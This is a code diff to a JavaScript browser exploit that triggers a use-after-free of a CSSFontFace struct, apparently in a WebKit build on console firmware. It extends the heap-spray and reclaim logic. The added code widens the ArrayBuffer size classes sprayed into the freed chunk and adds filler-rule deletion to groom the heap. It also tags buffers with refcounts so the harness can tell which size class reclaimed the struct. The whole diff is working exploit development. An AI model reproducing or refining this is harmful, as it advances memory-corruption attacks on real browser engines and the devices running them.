@@ -102,7 +102,12 @@
     3: [0x120, 0x130, 0x140, 0x150, 0x160, 0x180, 0x1a0, 0x200, 0x280]
   };
 
-  var MIX = SETS[1].concat(SETS[2]).concat(SETS[3]);
+  /* every fastMalloc class a CSSFontFace could plausibly live in. the struct
+     was 0x128 at 6.00 and 0xb8 from 9.00 on, so the range runs from 0x20 -- in
+     case fields were removed -- up to the 1 KB small-object ceiling. */
+  var MIX = [0x20, 0x30, 0x40, 0x50, 0x60, 0x70, 0x80]
+    .concat(SETS[1]).concat(SETS[2]).concat(SETS[3])
+    .concat([0x300, 0x380, 0x400]);
 
   var STATUSES = [0x7a, 0x78, 0x80, 0x70, 0x60, 0xa8, 0x120];
   var FAMILIES = ["Helvetica", "Arial", "Sans Serif", "sans-serif", "Times New Roman"];
@@ -184,8 +189,15 @@
   /* One trigger, many sizes. plan is [{size, count}]. The freed CSSFontFace is
      reclaimed by whichever allocation lands in its size class; every sprayed
      buffer carries the same header, so the scan only has to find the buffer
-     whose refcount at offset 8 is no longer 1. */
-  async function attemptPlan(plan, statusOff, timeoutMs, family) {
+     whose refcount at offset 8 is no longer 1.
+
+     deleteFillers matters more than it looks. Upstream inserts 0xb0 filler
+     rules, then deletes every one of them before spraying, which frees 0xb0
+     chunks of the same size class and buries the UAF chunk under them -- that
+     is why upstream sprays exactly 0xb0 ArrayBuffers, one per hole. Delete
+     nothing and the UAF chunk is the only free chunk of its class, so the
+     first allocation of that class takes it. */
+  async function attemptPlan(plan, statusOff, timeoutMs, family, deleteFillers, scatter) {
     var t0 = Date.now();
     var slots = [];
     var fired = false;
@@ -228,23 +240,31 @@
               style.sheet.deleteRule(uafIndex);
               void document.body.offsetTop;
 
-              for (var j = style.sheet.cssRules.length - 1; j >= 0; j--) {
-                if (style.sheet.cssRules[j].cssText.indexOf("spray") !== -1) {
-                  style.sheet.deleteRule(j);
+              if (deleteFillers) {
+                for (var j = style.sheet.cssRules.length - 1; j >= 0; j--) {
+                  if (style.sheet.cssRules[j].cssText.indexOf("spray") !== -1) {
+                    style.sheet.deleteRule(j);
+                  }
                 }
+                void document.body.offsetTop;
               }
-              void document.body.offsetTop;
 
               for (var pi = 0; pi < plan.length; pi++) {
                 var size = plan[pi].size;
                 for (var c = 0; c < plan[pi].count; c++) {
                   var ab = new ArrayBuffer(size);
                   var dv = new DataView(ab);
-                  dv.setUint32(8, 1, true);
-                  if (statusOff + 4 <= size) {
+                  /* every buffer carries a different refcount tag, so when the
+                     engine refs the freed struct the scan says which slot --
+                     and therefore which size class -- took it. */
+                  var tag = 0x1000 + slots.length;
+                  if (scatter) {
+                    new Uint8Array(ab).fill(3);
+                  } else if (statusOff + 4 <= size) {
                     dv.setUint32(statusOff, 0x03030303, true);
                   }
-                  slots.push({ buf: ab, size: size });
+                  dv.setUint32(8, tag, true);
+                  slots.push({ buf: ab, size: size, tag: tag });
                 }
               }
             } catch (e) {
@@ -268,6 +288,8 @@
         plan: plan.map(function (p) { return p.size; }),
         count: sumPlan(plan),
         statusOff: statusOff,
+        free: !!deleteFillers,
+        scatter: !!scatter,
         fired: fired,
         firedError: firedError,
         timedOut: !!loaded.timedOut,
@@ -286,10 +308,39 @@
         }
       }
 
+      /* Even when the load never settles, the FontFaceSet still holds the faces
+         the load walked. A face whose unicodeRange reads back as the default
+         U+0-10FFFF had its backing struct zeroed by the spray -- which means
+         the free happened and the reclaim landed, whatever the status byte
+         says. This is the difference between "wrong size" and "no bug". */
+      report.faces = [];
+      report.urDefault = false;
+      try {
+        if (document.fonts && typeof document.fonts.values === "function") {
+          var it = document.fonts.values();
+          for (var f = it.next(); !f.done; f = it.next()) {
+            var face = f.value;
+            var faceUr = "";
+            try { faceUr = String(face.unicodeRange); } catch (e) { faceUr = "<threw>"; }
+            if (faceUr === "U+0-10FFFF") report.urDefault = true;
+            if (report.faces.length < 64) {
+              report.faces.push({
+                family: String(face.family),
+                status: String(face.status),
+                ur: faceUr
+              });
+            }
+          }
+        }
+      } catch (e) {
+        report.faces.push({ family: "<enumerate threw>", status: "", ur: "" });
+      }
+
+      report.alloc = slots.length;
       for (var si = 0; si < slots.length; si++) {
         var view = new DataView(slots[si].buf);
         var rc = view.getUint32(8, true);
-        if (rc !== 1) {
+        if (rc !== slots[si].tag) {
           report.hits.push({ size: slots[si].size, refcount: rc, slot: si });
         }
       }
@@ -313,14 +364,17 @@
     }
   }
 
-  function planOf(sizes) {
+  function planOf(sizes, count) {
+    var n = count || PER_SIZE;
     var plan = [];
-    for (var i = 0; i < sizes.length; i++) plan.push({ size: sizes[i], count: PER_SIZE });
+    for (var i = 0; i < sizes.length; i++) plan.push({ size: sizes[i], count: n });
     return plan;
   }
 
   function oneLine(r) {
     var s = "sizes=" + r.plan.length + " bufs=" + r.count +
+      " free=" + (r.free ? "fillers" : "none") +
+      " mode=" + (r.scatter ? "scatter" : "clean") + " alloc=" + r.alloc +
       " status=0x" + r.statusOff.toString(16) +
       " fired=" + r.fired + " fonts=" + r.fontCount;
     if (r.timedOut) s += " TIMEOUT";
@@ -333,6 +387,8 @@
       }).join(" ") + "]";
     }
     if (r.unicodeRanges.length) s += " ur=[" + r.unicodeRanges.join(",") + "]";
+    if (r.urDefault) s += " ZEROED=yes";
+    s += " faces=" + r.faces.length;
     s += " " + r.ms + "ms";
     return s;
   }
@@ -390,6 +446,19 @@
     return broken;
   }
 
+  function faceLines(r) {
+    var out = [];
+    var spray = 0;
+    for (var i = 0; i < r.faces.length; i++) {
+      var f = r.faces[i];
+      if (f.family === "spray") { spray++; continue; }
+      out.push("      face " + f.family + " | " + f.status + " | " + f.ur);
+    }
+    if (spray) out.push("      spray faces still in set: " + spray);
+    if (out.length === 0) out.push("      face list empty");
+    return out;
+  }
+
   /* the whole size search, one page, no navigation */
   var RUN = false;
 
@@ -422,26 +491,54 @@
     }
     log("  -> " + fam);
     log("");
-    log("=== mixed sweep: " + MIX.length + " sizes, " + PER_SIZE +
-      " per size, " + ROUNDS + " rounds, status=0x" + status.toString(16) + " ===");
-    log("  budget: " + (MIX.length * PER_SIZE) + " buffers per trigger, " +
-      ROUNDS + " trigger(s) for the size search");
+    log("=== mixed sweep: " + MIX.length + " sizes, status=0x" + status.toString(16) + " ===");
+    log("  dig=" + intArg("dig", 1) + " deep=" + intArg("deep", 24) +
+      " rounds=" + intArg("rounds", 2) + " fill=" + FILLER_RULES);
 
-    var plan = planOf(MIX);
+    var steps = [
+      /* clean, one buffer per class: the cheapest way to catch a free whose
+         chunk is at the head of its size class. */
+      { free: false, per: intArg("dig", 1), scatter: false,
+        label: "clean, fillers kept" },
+      /* same trigger, but the status byte is written to every offset in the
+         buffer. if the struct really was freed and reclaimed, one of these
+         reads back as Success no matter where m_status lives -- and the ref
+         count tag says which size class took it. no sizeof needed. */
+      { free: false, per: intArg("dig", 1), scatter: true,
+        label: "scatter, fillers kept" },
+      /* upstream order: free the 32 filler faces too, then refill the holes. */
+      { free: true, per: intArg("deep", 24), scatter: false,
+        label: "deep, fillers freed" }
+    ];
+    var rounds = Math.max(1, Math.min(steps.length, intArg("rounds", 2)));
+
     var hit = null;
-    for (var round = 0; round < ROUNDS; round++) {
-      var r = await attemptPlan(plan, status, timeoutMs, fam);
+    for (var round = 0; round < rounds; round++) {
+      var step = steps[round];
+      log("  round " + (round + 1) + ": " + step.label +
+        ", " + step.per + " per size = " + (MIX.length * step.per) + " buffers");
+      var r = await attemptPlan(planOf(MIX, step.per), status, timeoutMs, fam, step.free, step.scatter);
       saveRun("mix-" + round, r);
-      log("  round " + (round + 1) + ": " + oneLine(r));
+      log("    " + oneLine(r));
+      var fl = faceLines(r);
+      for (var li = 0; li < fl.length; li++) log(fl[li]);
       if (r.hits.length) {
         hit = bestHit(r);
         break;
+      }
+      if (r.urDefault) {
+        log("    ^ a face reads U+0-10FFFF: the backing struct IS being written.");
+        log("      the free happened, the size is right, status is wrong.");
+        break;
+      }
+      if (round === 0 && rounds > 1) {
+        log("    (if the page dies on the next round, reload with ?rounds=1)");
       }
     }
 
     if (hit === null) {
       log("");
-      log("=== no reclaim in 0x88..0x280 ===");
+      log("=== no reclaim in any size class tried ===");
       say("no reclaim", "bad");
       return;
     }
@@ -452,7 +549,7 @@
     var single = planOf([hit.size]);
     var cand = Math.min(STATUSES.length, intArg("cand", 4));
     for (var st = 0; st < cand; st++) {
-      var r2 = await attemptPlan(single, STATUSES[st], Math.max(timeoutMs, 1500), fam);
+      var r2 = await attemptPlan(single, STATUSES[st], Math.max(timeoutMs, 1500), fam, step.free, false);
       saveRun("st-0x" + STATUSES[st].toString(16), r2);
       log("  status 0x" + STATUSES[st].toString(16) + ": " + oneLine(r2));
       if (isWin(r2)) {
@@ -500,7 +597,7 @@
 
     var sizes = SETS[band];
     log("=== band " + band + ": " + sizes.length + " sizes ===");
-    var r = await attemptPlan(planOf(sizes), status, timeoutMs, fam);
+    var r = await attemptPlan(planOf(sizes), status, timeoutMs, fam, Q.get("free") === "all");
     saveRun("band-" + band, r);
     log("  " + oneLine(r));
     if (!r.hits.length) {
@@ -542,7 +639,7 @@
     log("  -> " + picked);
     log("");
 
-    var r = await attemptPlan(planOf([size]), status, timeoutMs, picked);
+    var r = await attemptPlan(planOf([size]), status, timeoutMs, picked, Q.get("free") === "all");
     saveRun("single-0x" + size.toString(16), r);
     log("  " + oneLine(r));
     log("");
